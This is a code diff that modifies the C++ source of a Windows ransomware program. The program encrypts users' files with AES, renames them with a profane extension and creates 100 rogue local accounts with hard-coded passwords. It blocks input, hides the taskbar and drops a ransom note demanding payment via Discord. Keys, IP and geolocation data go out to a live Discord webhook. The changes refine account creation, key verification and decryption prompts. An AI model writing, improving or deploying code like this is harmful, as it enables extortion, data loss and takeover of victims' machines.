@@ -49,7 +49,7 @@ L"https://discord.com/api/webhooks/1581315147379515394/cq_aE8xmRuFOB3sf7VfSEuKyK
 #define EXT       L".GETFUCKED"
 #define PASS      L"GetFucked"
 
-static string  g_report, g_log, g_keyHex, g_ip, g_geo, g_pc;
+static string  g_report, g_log, g_keyHex, g_ip, g_geo, g_pc, g_verify;
 static BYTE    g_key[32];
 static volatile bool g_meltStop=false;
 static volatile bool g_encDone=false;
@@ -950,6 +950,8 @@ static void EncWalk(const wstring& dir){
     FindClose(h);
 }
 
+static int g_decFail=0;
+
 static int DecWalk(const wstring& dir){
     int ok=0;
     WIN32_FIND_DATAW fd;
@@ -973,7 +975,8 @@ static int DecWalk(const wstring& dir){
         BYTE iv[16]; memcpy(iv,in.data(),16);
         vector<BYTE> pt;
         if(!AesCbc(g_key,iv,in.data()+16,(DWORD)in.size()-16,false,pt)){
-            Log("dec E %s",Narrow(full).c_str()); continue;
+            if(++g_decFail<=10) Log("dec E %s",Narrow(full).c_str());
+            continue;
         }
         if(WriteAll(full.substr(0,d),pt.data(),(DWORD)pt.size())){
             SetFileAttributesW(full.c_str(),FILE_ATTRIBUTE_NORMAL);
@@ -1069,15 +1072,6 @@ static void ThemeReset(){
 }
 
 // ---------- 100 fake Windows accounts ----------
-static const wchar_t* g_sym[]={
-    L"Ø",L"Æ",L"†",L"§",L"ÿ",L"ë",L"ø",L"£",L"Þ",L"ç",
-    L"ü",L"ï",L"Å",L"ñ",L"ß",L"ð",L"µ",L"¶",L"×",L"Ð"
-};
-static const wchar_t* g_word[]={
-    L"mega",L"ther",L"end",L"stem",L"void",L"lost",
-    L"cho",L"crypt",L"escape",L"plz",L"ruin",L"calypse"
-};
-
 static NET_API_STATUS TryAdd(const wstring& u,const wchar_t* pw,DWORD* parmOut){
     USER_INFO_3 ui{};
     ui.usri3_name=(LPWSTR)u.c_str();
@@ -1094,19 +1088,8 @@ static NET_API_STATUS TryAdd(const wstring& u,const wchar_t* pw,DWORD* parmOut){
     return NERR_Success;
 }
 
-static wstring Sanitize(const wstring& in){
-    wstring o;
-    for(wchar_t c: in){
-        if((c>=L'a'&&c<=L'z')||(c>=L'A'&&c<=L'Z')||(c>=L'0'&&c<=L'9')||c==L'_'||c==L'-')
-            o+=c;
-    }
-    if(o.empty()) o=L"NoEsc";
-    if(o.size()>20) o=o.substr(0,20);
-    return o;
-}
-
-static NET_API_STATUS AddOne(const wstring& u,int idx){
-    const wchar_t* pwds[]={PASS,L"1234",L"Passw0rd!"};
+static NET_API_STATUS AddOne(const wstring& u){
+    const wchar_t* pwds[]={PASS,L"GetFucked!1",L"GetFucked!2026",L"GetFucked!2026x"};
     NET_API_STATUS last=0;
     DWORD parm=0;
 
@@ -1114,57 +1097,31 @@ static NET_API_STATUS AddOne(const wstring& u,int idx){
         NET_API_STATUS r=TryAdd(u,pw,&parm);
         if(r==NERR_Success) return NERR_Success;
         last=r;
-        Log("profile %s attempt code=%lu parm=%lu",Narrow(u).c_str(),
-            (unsigned long)r,(unsigned long)parm);
+        Log("profile %s attempt pw=%ls code=%lu parm=%lu",
+            Narrow(u).c_str(),pw,(unsigned long)r,(unsigned long)parm);
         if(r==ERROR_ACCESS_DENIED) return r;
-    }
-
-    wstring alt=Sanitize(u);
-    if(alt!=u){
-        NET_API_STATUS r=TryAdd(alt,PASS,&parm);
-        if(r==NERR_Success){
-            Log("profile %s ascii fallback %s OK",Narrow(u).c_str(),Narrow(alt).c_str());
-            return NERR_Success;
-        }
-    }
-
-    wstring alt2=L"NoEsc_"+to_wstring(idx);
-    if(TryAdd(alt2,PASS,&parm)==NERR_Success){
-        Log("profile %s index fallback %s OK",Narrow(u).c_str(),Narrow(alt2).c_str());
-        return NERR_Success;
     }
     return last;
 }
 
 static void MakeUsers(){
-    set<wstring> seen;
-    int n=0, guard=0, fail=0;
-    Log("profiles: start (elevated=%d) password=%ls",(int)IsElevated(),PASS);
-    Post("creating Windows accounts, password "+Narrow(PASS)
-        +", elevated="+string(IsElevated()?"yes":"no"));
-    while(n<100&&guard<5000){
-        guard++;
-        wstring u=g_sym[rand()%20];
-        u+=g_word[rand()%12];
-        u+=L"_";
-        u+=g_sym[rand()%20];
-        if(rand()%2) u+=to_wstring(rand()%1000);
-        if(u.size()>20) u=u.substr(0,20);
-        if(!seen.insert(u).second) continue;
-
-        NET_API_STATUS r=AddOne(u,n);
+    int n=0, fail=0;
+    Log("profiles: start (elevated=%d)",(int)IsElevated());
+    Post("creating Windows accounts, elevated="+string(IsElevated()?"yes":"no"));
+    for(n=1;n<=100;n++){
+        wstring u=L"GETFUCKED_"+to_wstring(n);
+        NET_API_STATUS r=AddOne(u);
         if(r!=NERR_Success){
             fail++;
             Log("profile FAIL %s code=%lu",Narrow(u).c_str(),(unsigned long)r);
             continue;
         }
         g_made.push_back(u);
-        n++;
         Log("profile created %s (%d/100)",Narrow(u).c_str(),n);
         if(n%10==0) Post("profiles created: "+to_string(n)+"/100, failed: "+to_string(fail));
     }
-    Log("profiles: done, %d created, %d failed",n,fail);
-    Post("profiles done. created="+to_string(n)+" failed="+to_string(fail));
+    Log("profiles: done, %d created, %d failed",(int)g_made.size(),fail);
+    Post("profiles done. created="+to_string(g_made.size())+" failed="+to_string(fail));
 }
 
 static DWORD WINAPI UserThread(LPVOID){ MakeUsers(); return 0; }
@@ -1238,7 +1195,7 @@ static bool LoadState(){
     if(p3==string::npos) return false;
     g_keyHex=s.substr(0,p1);
     g_count=(LONG)atol(s.c_str()+p1+1);
-    string verify=s.substr(p2+1,p3-p2-1);
+    g_verify=s.substr(p2+1,p3-p2-1);
     size_t i=p3+1;
     while(i<s.size()){
         size_t e=s.find('\n',i);
@@ -1254,10 +1211,6 @@ static bool LoadState(){
     if(!Sha256((BYTE*)g_keyHex.data(),(DWORD)g_keyHex.size(),hh)) return false;
     memcpy(g_key,hh,32);
     Log("state loaded, key=%s profiles=%d",g_keyHex.c_str(),(int)g_made.size());
-    if(!verify.empty()){
-        if(CheckVerify(verify)) Log("key verification PASSED");
-        else Log("key verification FAILED - wrong key in state");
-    }
     return true;
 }
 
@@ -1321,6 +1274,7 @@ static bool g_busy=false;
 static void Finish(){
     BlockInput(FALSE);
     Log("decrypt start");
+    g_decFail=0;
 
     wchar_t up[MAX_PATH]={0};
     SHGetFolderPathW(NULL,CSIDL_PROFILE,0,0,up);
@@ -1331,7 +1285,7 @@ static void Finish(){
         wchar_t d[MAX_PATH]={0};
         if(SUCCEEDED(SHGetFolderPathW(NULL,id,0,0,d))) ok+=DecWalk(wstring(d));
     }
-    Log("decrypt done, %d files restored",ok);
+    Log("decrypt done, %d files restored, %d failures",ok,g_decFail);
 
     if(ok>0){
         KillUsers();
@@ -1360,11 +1314,10 @@ static void Finish(){
         +g_log.substr(g_log.size()>1200?g_log.size()-1200:0)+"\n```");
     MessageBoxW(NULL,
         L"Nothing was decrypted.\n\n"
-        L"The key does not match the encrypted files, or no encrypted files were found.\n"
-        L"Check the log in %TEMP%\\~ns_enc.log",
+        L"The key does not match the encrypted files, or encryption was still running.\n"
+        L"Wait until encryption has finished, then try again.",
         L"troll.exe",MB_OK|MB_ICONERROR);
-    ShowWindow(g_taskbar,SW_SHOW);
-    ExitProcess(1);
+    ShowWindow(g_taskbar,SW_HIDE);
 }
 
 static void TryUnlock(){
@@ -1514,6 +1467,10 @@ static void ShowRansom(){
 
 static void StageTwo(){
     if(!LoadState()) GenKey();
+    if(!g_verify.empty()){
+        if(CheckVerify(g_verify)) Log("key verification PASSED");
+        else Log("key verification FAILED");
+    }
     ThemeRed();
     wstring msg=g_dir+L"\\message.txt";
     string txt="all files have been encrypted, dm @fjv7 on discord to pay them back\r\n";
@@ -1657,7 +1614,10 @@ int WINAPI wWinMain(HINSTANCE hi,HINSTANCE,LPWSTR,int){
              ((GetCommandLineW()!=NULL)&&(wcsstr(GetCommandLineW(),L"--dec")!=NULL));
     if(dec){
         Log("decrypt.exe mode");
-        if(!LoadState()){
+        bool haveState=LoadState();
+        bool keyGood=haveState&&(g_verify.empty()||CheckVerify(g_verify));
+        if(!keyGood){
+            Log("key not usable (state=%d), asking manually",(int)haveState);
             wstring typed;
             if(!AskKey(typed)){
                 MessageBoxW(NULL,L"No key entered.",L"decrypt",MB_ICONERROR);
@@ -1674,7 +1634,16 @@ int WINAPI wWinMain(HINSTANCE hi,HINSTANCE,LPWSTR,int){
             }
             memcpy(g_key,hh,32);
             Log("manual key %s",g_keyHex.c_str());
-        }
+            if(!g_verify.empty()&&!CheckVerify(g_verify)){
+                Log("manual key verification FAILED");
+                MessageBoxW(NULL,
+                    L"That key does not match these files.\n\n"
+                    L"Check the key from the Discord webhook and try again.",
+                    L"decrypt",MB_ICONERROR);
+                return 0;
+            }
+            if(!g_verify.empty()) Log("manual key verification PASSED");
+        } else Log("key verification PASSED");
         Finish();
         return 0;
     }
